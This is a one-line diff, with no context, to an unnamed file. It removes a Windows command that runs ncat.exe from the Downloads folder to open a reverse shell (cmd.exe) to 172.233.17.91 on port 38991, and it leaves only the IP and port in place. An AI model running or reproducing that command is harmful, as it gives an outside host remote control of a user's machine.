@@ -1,1 +1,1 @@
-cmd /c %USERPROFILE%\Downloads\ncat.exe 172.233.17.91 38991 -e cmd.exe
+172.233.17.91 38991 
